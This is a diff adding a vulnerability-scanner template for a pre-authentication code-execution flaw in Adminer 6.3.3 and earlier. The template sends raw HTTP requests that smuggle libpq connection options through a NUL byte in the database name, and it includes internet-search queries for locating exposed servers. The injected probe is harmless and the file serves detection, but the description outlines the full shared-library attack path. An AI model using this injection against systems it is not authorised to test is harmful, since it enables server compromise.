@@ -1,0 +1,71 @@
+id: adminer-pdo-pgsql-nul-byte-rce
+
+info:
+  name: Adminer <= 6.3.3 - Pre-Auth RCE via PDO PostgreSQL NUL Byte
+  author: FLX
+  severity: critical
+  description: Adminer through 6.3.3 does not reject NUL bytes in the database name before building the PDO PostgreSQL DSN. With pdo_pgsql available and selected via ext=pdo, a NUL byte in the db parameter truncates the DSN so the username is parsed as libpq connection options. An unauthenticated attacker can inject options such as sslkey to load a request-uploaded shared library as an OpenSSL engine and execute code as the web server user.
+  impact: An unauthenticated attacker who can reach the Adminer login page can execute arbitrary code on the server as the web server user.
+  remediation: Upgrade to Adminer 6.3.4 or later, which rejects NUL bytes in PDO DSNs. As a temporary workaround, put HTTP authentication in front of Adminer or reject requests containing %00 in the query string.
+  reference:
+    - https://github.com/vrana/adminer/security/advisories/GHSA-ppcf-545x-q33p
+    - https://github.com/vrana/adminer/releases/tag/v6.3.4
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cwe-id: CWE-88,CWE-158
+    cpe: cpe:2.3:a:adminer:adminer:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: adminer
+    product: adminer
+    shodan-query: 'http.title:"Login - Adminer"'
+    fofa-query: 'title="Adminer" || body="Adminer"'
+  tags: adminer,pdo,pgsql,nul-byte,rce,unauth,vuln
+
+variables:
+  probe: "{{randstr}}"
+  inject_user: "sslmode=invalid_{{probe}}"
+
+http:
+  - raw:
+      - |
+        GET {{BaseURL}} HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        POST {{BaseURL}}?ext=pdo&pgsql=127.0.0.1%3A15432&username={{url_encode(inject_user)}}&db=a%00 HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        token={{token}}&auth[driver]=pgsql&auth[server]=127.0.0.1%3A15432&auth[username]={{url_encode(inject_user)}}&auth[password]=x&auth[db]=a%00&nuclei=1
+
+    cookie-reuse: true
+    redirects: false
+
+    extractors:
+      - type: regex
+        name: token
+        part: body
+        group: 1
+        regex:
+          - "(?s)<div id=['\"]lang['\"]>.*?<input type=['\"]hidden['\"] name=['\"]token['\"] value=['\"]([^'\"]+)['\"]"
+        internal: true
+
+    matchers-condition: and
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 403'
+          - 'contains(body, "Adminer")'
+          - 'contains(body, "SQLSTATE[08006]")'
+        condition: and
+
+      - type: word
+        part: body
+        words:
+          - "{{probe}}&#039;"
+          - "{{probe}}&#39;"
+          - "{{probe}}&apos;"
+        condition: or
